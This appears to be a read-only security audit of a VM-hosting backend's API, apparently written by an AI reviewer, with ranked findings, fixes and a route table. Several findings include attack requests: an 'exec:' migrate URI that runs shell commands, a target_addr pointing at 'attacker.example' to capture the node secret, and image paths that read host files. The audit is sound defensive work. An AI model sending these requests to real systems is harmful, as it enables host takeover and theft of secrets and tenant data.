@@ -1,0 +1,314 @@
+SecBackend — read-only security review of the control-plane server (2026-12-05)
+Scope: backend/cmd/api-server/**, backend/api/{auth,graphql,security,websocket,monitoring,orchestration}/**,
+backend/core/auth/**, backend/core/netutil/**, backend/pkg/{config,middleware,services}/**. Tree reviewed as-is on main
+(HEAD 6196a576). No edits, no builds, no tests run. Files modified/untracked in scope at review time (git status):
+ M backend/cmd/api-server/main.go, M backend/cmd/api-server/middleware.go, M backend/pkg/config/config.go,
+ ?? backend/cmd/api-server/server_{lifecycle,metrics,middleware,ratelimit}.go, ?? zz_routedump_test.go
+
+Plan: (1) route table + gates from registration calls; (2) authn/session; (3) /internal gate; (4) injection/files;
+(5) money; (6) DoS; (7) info exposure; (8) crypto/TLS.
+
+== Batch 1 (confirmed so far; ranked in the final section) ==
+C1 POST /api/vms (and /api/v1/vms) image = arbitrary host path -> qemu-img convert copies any file the api-server can
+   read into the caller's new guest disk. cluster.go:464-543 (req.Image -> spec.Image, no validation), cluster.go:367,
+   core/vm/driver_kvm_enhanced.go:1151-1171,1211-1216 (only http(s):// prefix rejected; json:/nbd:/ssh:/ftp: and
+   absolute paths such as /var/lib/novacron/vms/<other-vm>/disk.qcow2 pass). Precondition: any logged-in user,
+   including a self-registered viewer (no role check on the create route).
+H1 POST /api/nodes/{id}/drain: no role check (node_admin.go:419-521). Any logged-in user drains any node, which
+   queues migrations of every tenant's VMs on it and marks unplaced ones 'migrating'.
+H2 Open self-registration places every new account in the shared default org as active (main.go:705-765,
+   core/auth/simple_auth_manager.go:79-83); VM create/delete/start/stop/pause/migrate have no role check
+   (main.go:1185,1235-1245,1638-1764), so a self-registered viewer can delete or stop every default-org VM.
+M  Registration skips the password policy (main.go:721-741; validateCanonicalPassword only on reset, main.go:848).
+M  Payout pay: Stripe transfer before DB commit, no Idempotency-Key, request context used after the transfer
+   (marketplace_payouts.go:224-271, billing_stripe.go:81-134) -> double payout on retry after a failed commit.
+M  Stripe webhook marks invoice paid by client_reference_id only; no amount or session-id check
+   (billing_stripe.go:223-228).
+M  Overlapping admin-chosen invoice periods double-bill usage and marketplace lines (billing_invoices.go:384-392,
+   264-269: uniqueness is exact (org,start,end) only; parseInvoicePeriod accepts end<=start).
+
+STATUS: authn/session, VM routes, marketplace orders, invoices, stripe, payouts read | NEXT: billing_collect,
+usage, internal routes, migration auth, work units, backups, networks, cluster_join, ws, graphql, security api,
+admin users, middleware/ratelimit, config, alerts; then route table and final ranking.
+
+== Batch 2 (confirmed) ==
+C2 RCE on the node: POST /api/vms/{id}/migrate (and /migrate/async) body {"target_node":"x","uri":"exec:<shell>"}.
+   main.go registerVMMigrateRouteWithPreflight (uri copied to options["uri"], no validation) -> core/vm
+   vm_operations.go:861-876 (explicit uri honoured as-is) -> driver_kvm_migrate.go:245-247,~271 (QMP "migrate"
+   {"uri": uri}). QEMU's exec: transport runs the string through /bin/sh as the qemu process user (the api-server's
+   account); file:<path> writes guest RAM to any path that account can write. Same in migrate_jobs.go:286-305.
+   Precondition: any logged-in user with a running KVM VM visible in their org; a self-registered viewer can
+   create and start one (no role check on create/start). Only requireOrgScope is checked.
+C3 Shared node secret exfiltration: same routes with {"target_node":"anything","target_addr":"attacker:80"}.
+   migration_arch_gate.go:118-135 checkMigrationArch -> cluster.go:180-197 fetchPeerCapacityFor sends
+   GET http://attacker:80/internal/cluster/capacity with X-Migration-Secret = nodeCredential(target_node), which
+   falls back to NOVACRON_MIGRATION_SECRET for any id not in NOVACRON_NODE_SECRETS (cluster_join.go:137-145). Runs
+   before the migration; the VM need not be running. With block migration the core sends it again
+   (vm_operations.go:1028-1062, MIGRATION_SECRET wins). The secret opens every /internal/* route on every node,
+   incl. POST /internal/vms/create whose clusterCreateSpec carries Command/Args/Env (cluster.go:662-690) = native
+   command execution on any node without the admin gate. Precondition: any logged-in user with any visible VM.
+H1 update: node_admin.go is modified in the working tree by another worker (adds requireAnyRoleMiddleware
+   admin/super-admin around /nodes/{id} and /nodes/{id}/drain). HEAD 6196a576 is ungated.
+
+STATUS: + internal gates, cluster join, migration, work units, backups, websocket, graphql, 2FA, admin users |
+NEXT: health/info, metrics/pprof, usage routes, networks, orchestration API, security handlers, then table+ranking.
+
+== Batch 3 (confirmed, sent to Main: C1, H2) ==
+see final report below.
+(superseded by final report)
+
+==================================================================================================================
+FINAL REPORT — SecBackend (read-only; HEAD 6196a576 plus the working tree as of review; line numbers in main.go
+drift because other workers are editing it, so the function name is given as well)
+Files in scope that were modified/untracked during the review: main.go, middleware.go, cluster.go, fabric_jobs.go,
+fabric_work_units.go, node_admin.go, pkg/config/config.go (M); server_*.go, backup_sidecar.go (??).
+==================================================================================================================
+
+CRITICAL
+C1. Arbitrary host file -> guest disk (cross-tenant disk read, host file read).
+    Request: POST /api/vms {"name":"x","image":"/var/lib/novacron/vms/<victim-vm-id>/disk.qcow2"} (or /etc/shadow,
+    the api-server's env files, json:{...}/nbd:// /ssh:// pseudo-URLs). Also POST /api/marketplace/orders "image"
+    (runs on the operator's node).
+    Code: cluster.go clusteredCreateHandler (req.Image -> spec.Image, ~l.474/542, no check); createVMLocal l.367;
+    core/vm/driver_kvm_enhanced.go:1151-1171 qemu-img convert -O qcow2 <image> <disk> with no -f;
+    resolveBootImage l.1211-1216 rejects only "http://"/"https://" prefixes. marketplace_orders.go:210,270-274.
+    Precondition: any logged-in user (no role check on POST /vms; self-registration is open, see H2).
+    Impact: another tenant's disk (or any file the api-server can read) becomes the attacker's VM disk; booting it
+    and reading it from the guest exposes the data. The qemu-img error text reaches the client on the marketplace
+    path (502 "order guest could not be created: ..."), which also tells the caller whether a path exists.
+    Fix: accept only an image name, resolved with safeJoin under the images cache dir (refuse symlinks); pass
+    -f qcow2|raw explicitly; refuse any value containing ':'.
+C2. Host command execution through the migrate URI.
+    Request: POST /api/vms/{id}/migrate (or /api/v1/..., or /vms/{id}/migrate/async)
+    {"target_node":"n2","uri":"exec:sh -c 'id > /tmp/p'"}.
+    Code: main.go registerVMMigrateRouteWithPreflight (options["uri"]=req.URI); migrate_jobs.go:286-305;
+    core/vm/vm_operations.go:861-876 (an explicit uri is honoured as-is); driver_kvm_migrate.go:245-247 and the
+    QMP "migrate" {"uri": uri} call. QEMU's exec: transport runs the string with /bin/sh as the qemu user (the
+    api-server account); file:<path> writes guest RAM to any writable path.
+    Precondition: any logged-in user with a running KVM VM in their org scope (a viewer can create and start one).
+    Fix (assigned by Main to GoRoot-3/GoCore-3): drop "uri" from the public routes; in core/vm allow only tcp:
+    URIs built from registered peers.
+C3. The fabric secret is sent to an address the client chooses.
+    Request: POST /api/vms/{id}/migrate {"target_node":"anything","target_addr":"attacker.example:80"}.
+    Code: migration_arch_gate.go:118-135 checkMigrationArch(probeAddr=target_addr) -> cluster.go:180-197
+    fetchPeerCapacityFor sets X-Migration-Secret = nodeCredential(target_node); cluster_join.go:137-145 falls back to
+    NOVACRON_MIGRATION_SECRET for any id without its own entry. Block migration sends it again
+    (core/vm/vm_operations.go:1028-1062, 1095-1124, where MIGRATION_SECRET takes precedence).
+    Precondition: any logged-in user with any VM visible in their org; the VM need not run, because the preflight
+    fires before the migration.
+    Impact: with the secret, every /internal/* route on every node answers, including POST /internal/vms/create, whose
+    clusterCreateSpec takes Command/Args/Env (cluster.go:260-265, 662-690, vmTypeForSpec -> Process VM). That is
+    native command execution on every node with no admin gate, plus /internal/migrate/incoming,
+    /internal/billing/usage (all orgs' usage) and /internal/fabric/vm-delete.
+    Fix (assigned): accept target_addr only when it equals vmManager.MigrationPeers()[target_node], and make every
+    helper that attaches X-Migration-Secret refuse unregistered addresses.
+
+HIGH
+H1. Node drain with no role check at HEAD.
+    Request: POST /api/nodes/<node-id>/drain. Code: node_admin.go:419-521 (HEAD). Precondition: any logged-in
+    user. Impact: queues live migrations of every tenant's VMs off a node and parks the unplaced ones 'migrating';
+    GET /api/nodes/{id} also exposes fabric-wide VM counts. The working tree now carries an uncommitted fix
+    (requireAnyRoleMiddleware admin/super-admin on both routes); confirm it lands.
+H2. Anonymous self-signup joins the shared default org, and VM mutations have no role check.
+    Code: main.go registerPublicRoutes registerHandler (POST /auth/register and /api/auth/register, no toggle,
+    tenant_id ignored); core/auth/simple_auth_manager.go:79-83 (INSERT ... status 'active', organization_id = the
+    default org); createCanonicalAdminUser inserts organization_id NULL, which scanUser maps to the same default org
+    (simple_auth_manager.go:174-177). No role gate on POST /vms, DELETE /vms/{id}, /vms/{id}/{start,stop,pause,
+    resume,restart,migrate,migrate/async}, POST /transfers, POST/PUT/DELETE /vms/{vm_id}/interfaces (main.go
+    registerSecureAPIRoutes, registerVMDeleteRouteWithDeleter, registerVMPowerRoute; fabric_transfers.go:387).
+    Precondition: anonymous (registration), then logged in as the resulting viewer.
+    Impact: a stranger stops, deletes or migrates every default-org VM; reads default-org invoices
+    (/billing/invoices), usage, job command lines and job stdout/stderr (/compute/jobs/{id} logs,
+    fabric_jobs.go:170-203), work-unit logs, backups list; and reaches C1/C2/C3. No API exists to create
+    organizations or move users, so every deployment has one org in practice.
+    Fix: gate VM/transfer/interface mutations with requireAnyRole("operator","admin","super-admin"); make
+    registration opt-in (env, default off) and leave new users pending until verify-email; run
+    validateCanonicalPassword in registerHandler.
+
+MEDIUM
+M1. Double payout. marketplace_payouts.go:224-271 + billing_stripe.go:81-134: the Stripe transfer is sent before
+    the row is marked paid, with no Idempotency-Key, and the post-transfer UPDATE/COMMIT uses r.Context(). If the
+    admin's client disconnects (or the commit fails) after Stripe accepted, the payout stays 'accrued' and a retry
+    pays again. Precondition: admin action plus a disconnect/failure. Fix: set Idempotency-Key: payout-<id> on
+    /v1/transfers and run the bookkeeping on context.Background(), or mark the payout 'paying' and commit before
+    calling Stripe.
+M2. The Stripe webhook trusts client_reference_id alone. billing_stripe.go:223-228 marks any open invoice paid for a
+    checkout.session.completed with payment_status=paid; it checks neither amount_total == total_cents nor id ==
+    the stored payment_reference. Any other Checkout/Payment Link on the same Stripe account that lets the payer
+    set client_reference_id (Payment Links accept ?client_reference_id=) pays any invoice for any amount, and
+    payouts then accrue from it (marketplace_payouts.go:94-133). Precondition: the Stripe account is used for
+    anything else. Fix: require amount_total and currency to match, and id == payment_reference.
+M3. Overlapping invoice windows double-bill. billing_invoices.go:384-392,264-269, parseInvoicePeriod l.539-552:
+    uniqueness is the exact (org,start,end) only, end<=start is accepted, and nothing marks usage as invoiced.
+    Generating Dec 1-Jan 1 and then Dec 1-Dec 15 bills December twice, and marketplace lines are paid out twice.
+    Precondition: admin. Fix: reject start>=end and any window overlapping an existing non-void invoice for that
+    org.
+M4. 2FA can be removed, and backup codes read, with only an access token. backend/api/security/handlers.go:891-
+    912 Disable2FA, 932-950 GetBackupCodes (plaintext codes), 745 Setup2FA (re-setup overwrites the secret); none
+    requires a current TOTP code or the password, and disabling does not bump users.updated_at, so other sessions
+    survive. Precondition: a stolen bearer token (24h TTL). Fix: require a valid TOTP/backup code (or the password)
+    for disable/regenerate/setup-when-enabled, and stop returning stored codes after enrolment.
+M5. The GraphQL volume API has no role check and no tenancy. main.go registerCanonicalGraphQLRoute (requireAuth
+    only) -> backend/api/graphql/http.go:52-107, resolvers.go:43-131: any user lists every volume (with vm_id),
+    creates volume files of any size (size*GiB, sparse truncate) and changes any volume's tier. A huge page value
+    overflows page*pageSize into a negative slice index (resolvers.go:56-66): panic, turned into a 500 by
+    recoverMiddleware. Fix: operator+ for mutations, scope by org, bound size and page.
+M6. Catalog networks are fabric-global. networks.go:449-462 resolveCatalogNetwork checks existence only, and
+    networks has no org column; any user puts a VM (POST /vms network_id) on any admin-created bridge/VLAN, which
+    puts it on the same L2 segment as other tenants' guests. Fix: an org/allow-list column checked in
+    resolveCatalogNetwork.
+M7. Cross-tenant VM events. realtime_events.go:243-261 publishes every VM's id/name/state to all /api/ws/alerts
+    viewers (websocket/handlers.go:1358-1375, no org filter), and GET /api/monitoring/alerts
+    (registerSecureAPIRoutes) returns the global alert store including "VM error: <name>" messages; operators of
+    any org can acknowledge any alert (realtime_events.go:95-108). Fix: tag alerts with an org and filter per
+    client.
+M8. Node-to-node traffic is cleartext by default. netutil/peer.go PeerScheme defaults to http, so
+    X-Migration-Secret travels in the clear on every RPC; PeerHTTPClient without a CA file is &http.Client{}
+    with no timeout (callers bound most requests with contexts). Fix: default to https in production units;
+    refuse to start with a cluster secret and http peers outside loopback.
+
+LOW
+L1. Email enumeration: GET /api/auth/check-email (public, main.go checkEmailHandler) answers available true/
+    false; registerHandler returns the raw pq error ("failed to create user: ... users_email_key") with 400; login
+    skips bcrypt for unknown usernames (simple_auth_manager.go:34-39), a timing oracle.
+L2. TOTP and backup codes are stored in plaintext (two_factor_service.go:138-160; encryptionKey unused); a TOTP code
+    can be replayed within its ±1-step window (no last-step check, l.349-359).
+L3. Login fails open on a 2FA lookup error: main.go userHasEnabledTwoFactor returns false on any
+    GetUserTwoFactorInfo error (e.g. an undecodable backup_codes JSON or a DB hiccup), and login then issues a full
+    session without the second factor.
+L4. /internal/* is exempt from the API rate limiter (server_ratelimit.go:63-69) and NOVACRON_MIGRATION_SECRET has no
+    minimum length (config.Validate checks AUTH_SECRET only), so a weak secret can be guessed online.
+L5. The JWT parser does not require exp and accepts any HMAC alg (main.go validateJWT). All minted tokens carry exp
+    and the iat/updated_at check still applies; pin HS256 with jwt.WithValidMethods and require exp.
+L6. Error text that reaches clients: 502 bodies carry Stripe's error, peer responses (cluster dispatch, internal
+    RPC bodies with addresses) and qemu-img output (marketplace orders); fabric_jobs.go:132-139 returns err.Error()
+    on 503.
+L7. Registration costs one bcrypt per request and is limited only by the generic 50 rps/IP limiter: CPU burn from
+    one IP. Signup throttling follows from H2's toggle.
+L8. Any user sees fabric topology and addresses: GET /api/cluster, /api/cluster/nodes, /api/cluster/links (node
+    addr, arch, capacity, VM counts), /api/monitoring/metrics.
+
+LEADS (unconfirmed)
+LD1. core/vm/driver_kvm_migrate.go:864-877 starts the incoming-block NBD server on 0.0.0.0 with a writable export
+     and no TLS or auth, and the incoming RAM listener is tcp:0.0.0.0:<port> (main.go /internal/migrate/incoming).
+     Anyone on the network could write the destination disk or race the source with a crafted migration stream.
+     Still to check: port predictability (AllocateMigrationPort), the window length, and host firewalling.
+LD2. A compromised peer can inject usage for any org: collectPeerUsage/importCollectedEvent
+     (billing_collect.go:157-174) trusts the peer's event_type, quantity (negative values included) and vm_id. A
+     negative total violates CHECK total_cents>=0 and aborts generate for every org (billing_invoices.go:421-426
+     returns on the first error). Still to check: whether recordUsageEvent anywhere accepts a negative quantity.
+LD3. There is no per-user cap on WebSocket connections (websocket/handlers.go addMetricsClient/addAlertClient);
+     only the generic HTTP limiter applies to upgrades. Still to check: memory per client under load.
+LD4. GET /api/marketplace/orders refreshes every active order with a peer status call, one after another
+     (marketplace_orders.go:344-346); an admin listing with many orders on unreachable peers may run past
+     WRITE_TIMEOUT. Still to check: fetchRemoteJobStatus's timeout.
+LD5. backend/api/auth, backend/api/monitoring and backend/pkg/middleware are not imported by the canonical server
+     (only backend/cmd/auth-test imports pkg/middleware), so they are not reachable in production. They were not
+     reviewed further.
+
+CHECKED, NO FINDING
+- authenticateToken (auth_session.go:123-183): HS-only signature, purpose claim refused, iat vs users.updated_at,
+  sid session check, inactive user refused. Refresh rotation with reuse detection; reset-password revokes all
+  sessions; logout revokes.
+- internalAuthOK (cluster_join.go:170-181): fails closed with no secret, uses constant-time compare; every
+  /internal handler calls it (incoming, abort, capacity, probe, vms/create, leave, fabric vm-*, work-units/*,
+  billing/usage); /internal/cluster/join verifies an HMAC keyed per node plus a ±60s window and calls the joiner
+  back before registering it.
+- Fabric jobs and work units: submit/retry/artifacts are admin-only plus the opt-in header; reads are org-scoped;
+  prepare/checkpoint ids go through uuid.Parse; safeJoin is used for migration dirs.
+- Backups: create/restore/delete need operator+ plus requireOrgScope/orgVisible; paths are server-generated uuids;
+  restore stays on the node that holds the file.
+- Invoices: non-admins are scoped to their own org (invoiceScope/callerOrganization); mark-paid, void and generate
+  are admin-only; pay requires status open. Payout generation stamps lines in one tx (no double count). Order price
+  and take_rate are snapshotted server-side; offer status moves are restricted.
+- The webhook fails closed (503) with no STRIPE_WEBHOOK_SECRET; signature HMAC with a ±5 min window.
+- SQL: the only fmt.Sprintf SQL (main.go listCanonicalAdminUsers/updateCanonicalAdminUser, networks.go:132,
+  billing_invoices.go:452/629) interpolates placeholder indexes and fixed column names only.
+- CORS: exact-origin echo, never "*"; WebSocket CheckOrigin requires same host or an allow-listed origin.
+- pprof and /metrics are served only on NOVACRON_METRICS_ADDR, and pprof only with NOVACRON_PPROF.
+- 500s never carry the message (writeJSONError). The login limiter trusts X-Forwarded-For only from
+  NOVACRON_TRUSTED_PROXIES peers and walks the chain right to left (netutil/clientip.go:81-114).
+- The alert webhook URL comes from the environment only (host_alerts.go:234): no SSRF.
+- AUTH_SECRET must be at least 16 chars and not the default (config.go:165-167,234). bcrypt uses DefaultCost (10).
+  There is no InsecureSkipVerify on any server path (only core/auth/email_service.go, behind SkipTLSVerify config).
+
+ROUTE TABLE (from the registration calls; "auth" = requireAuth/wsAuth JWT; "org" = per-object org scoping)
+Method Path                                              Gate                                   Org-scoped
+POST   /auth/login, /api/auth/login                       public, login rate limit               -
+POST   /auth/register, /api/auth/register                 PUBLIC (H2)                            -
+GET    /api/auth/check-email                              PUBLIC (L1)                            -
+POST   /api/auth/forgot-password|reset-password|verify-email|resend-verification   public (token) -
+POST   /api/auth/2fa/verify-login                         public (pending_2fa token)             -
+POST   /api/auth/refresh, /api/auth/logout                public (refresh token / bearer)        own session
+GET    /api/auth/me, /api/auth/sessions                   auth                                   own
+GET    /api/cluster/admissions; POST .../select           auth                                   own
+POST|GET /api/auth/2fa/{setup,qr,verify,enable,disable,status,backup-codes}  auth (no step-up, M4)  own
+*      /api/security/*, /api/admin/security/* (20 routes) auth + admin                           no
+GET    /api/ws/security/events, /api/security/events/stream  wsAuth + admin                      no
+GET|POST|PUT|DELETE /api/admin/users[/{id}[/roles]]       auth + admin                           no
+POST   /graphql                                           auth only (M5)                         NO
+GET    /api/ws|/ws /console/{vmId}                        wsAuth + operator (501: console nil)   no
+GET    /api/ws|/ws /metrics, /alerts                      wsAuth + viewer                        NO (M7)
+GET    /api/ws|/ws /logs, /logs/{source}                  wsAuth + admin                         no
+--- registerSecureAPIRoutes + registerNetworkRoutes, mounted under /api AND /api/v1 (auth) ---
+GET    /vms                                               auth                                   yes
+POST   /vms                                               auth, no role (H2, C1)                 yes (claim org)
+GET    /vms/{id}                                          auth                                   yes
+DELETE /vms/{id}                                          auth, no role (H2)                     yes
+POST   /vms/{id}/{start,stop,pause,resume,restart}        auth, no role (H2)                     yes
+POST   /vms/{id}/migrate, /vms/{id}/migrate/async         auth, no role (C2, C3)                 yes
+GET    /migrate/jobs/{job_id}                             auth                                   yes
+POST   /vms/{id}/backups                                  auth + operator                        yes
+GET    /vms/{id}/backups, /backups, /backups/{id}         auth                                   yes
+POST   /backups/{id}/restore; DELETE /backups/{id}        auth + operator                        yes
+GET    /vms/{id}/metrics                                  auth                                   yes
+GET    /monitoring/metrics                                auth                                   host-level
+GET    /monitoring/vms                                    auth                                   yes
+GET    /monitoring/alerts                                 auth                                   NO (M7)
+POST   /monitoring/alerts/{id}/acknowledge                auth + operator                        NO
+GET|POST /vms/{vm_id}/interfaces; GET|PUT|DELETE .../{id} auth, no role                          yes (VM)
+GET    /networks, /networks/{id}                          auth                                   vm_count only
+POST   /networks; DELETE /networks/{id}                   auth + admin                           no
+--- /api only ---
+GET    /cluster, /cluster/nodes, /cluster/links           auth (L8)                              no
+GET    /nodes/{id}; POST /nodes/{id}/drain                auth, NO role at HEAD (H1); WT: admin  no
+POST   /compute/jobs                                      auth + admin + header                  -
+GET    /compute/jobs, /compute/jobs/{id}; POST .../cancel auth                                   yes
+POST   /compute/work-units, /{id}/retry, /artifacts       auth + admin + header                  -
+GET    /compute/work-units/{id}                           auth                                   yes
+POST   /transfers                                         auth, no role                          yes (VM)
+GET    /transfers, /transfers/{id}                        auth                                   yes
+GET    /billing/usage, /billing/usage/summary             auth (admin: ?org_id/all)              yes
+POST   /billing/usage/collect                             auth + admin                           -
+POST   /billing/invoices/generate                         auth + admin                           -
+GET    /billing/invoices, /billing/invoices/{id}          auth                                   yes
+POST   /billing/invoices/{id}/pay                         auth                                   yes
+POST   /billing/invoices/{id}/mark-paid, /void            auth + admin                           -
+GET    /marketplace/operators                             auth + admin                           -
+POST   /marketplace/operators; GET|PUT /operators/me      auth + operator                        own org
+PUT    /marketplace/operators/{org_id}/status             auth + admin                           -
+GET    /marketplace/nodes                                 auth (admin all, else own)             yes
+PUT    /marketplace/nodes/{node_id}                       auth + admin                           -
+GET    /marketplace/offers, /offers/{id}                  auth (listed, or own/admin)            yes
+POST   /marketplace/offers; PUT /offers/{id}              auth + operator, owner                 yes
+POST   /marketplace/offers/{id}/status                    auth + operator, owner (admin: pause)  yes
+POST   /marketplace/orders                                auth + operator (C1 via image)         buyer org
+GET    /marketplace/orders, /orders/{id}                  auth                                   yes
+POST   /marketplace/orders/{id}/{stop,start,cancel}       auth + operator, buyer or admin        yes
+POST   /marketplace/orders/{id}/review                    auth, buyer                            yes
+POST   /marketplace/payouts/generate, /payouts/{id}/pay   auth + admin                           -
+GET    /marketplace/payouts                               auth + operator (own) / admin          yes
+GET    /marketplace/earnings                              auth + operator                        own
+GET    /marketplace/admin/stats                           auth + admin                           -
+*      /orchestration/* (31 routes)                       auth + admin (subrouter middleware)    no
+--- off-JWT ---
+POST   /webhooks/stripe                                   Stripe-Signature HMAC; 503 w/o secret  -
+*      /internal/migrate/incoming|abort, /internal/cluster/capacity|probe|leave, /internal/vms/create,
+       /internal/fabric/vm-start|vm-stop|vm-delete|vm-logs/{id}|vm-status/{id},
+       /internal/fabric/work-units/artifacts/{hash}|prepare|{id}/checkpoint, /internal/billing/usage
+                                                          X-Migration-Secret (internalAuthOK)    -
+POST   /internal/cluster/join                             X-Join-Signature HMAC + callback       -
+GET    /health, /livez, /readyz, /api/info                public                                 -
+GET    /metrics (+/debug/pprof/* if NOVACRON_PPROF)       separate NOVACRON_METRICS_ADDR listener -
+
+STATUS: review complete; C1/C2/C3/H2 reported to Main (C2/C3 assigned to GoRoot-3/GoCore-3) | NEXT: none
